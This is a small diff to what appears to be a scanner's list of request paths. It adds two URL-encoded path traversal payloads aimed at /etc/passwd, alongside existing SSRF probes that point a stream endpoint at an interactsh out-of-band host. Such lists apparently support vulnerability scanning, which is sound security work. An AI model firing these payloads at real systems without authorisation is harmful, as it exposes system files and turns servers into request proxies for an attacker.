@@ -1,3 +1,5 @@
 /auth
 /api/public/stream?url=http://{{interactsh-url}}/x.mp4
 /public/stream?url=http://{{interactsh-url}}/x.mp4
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
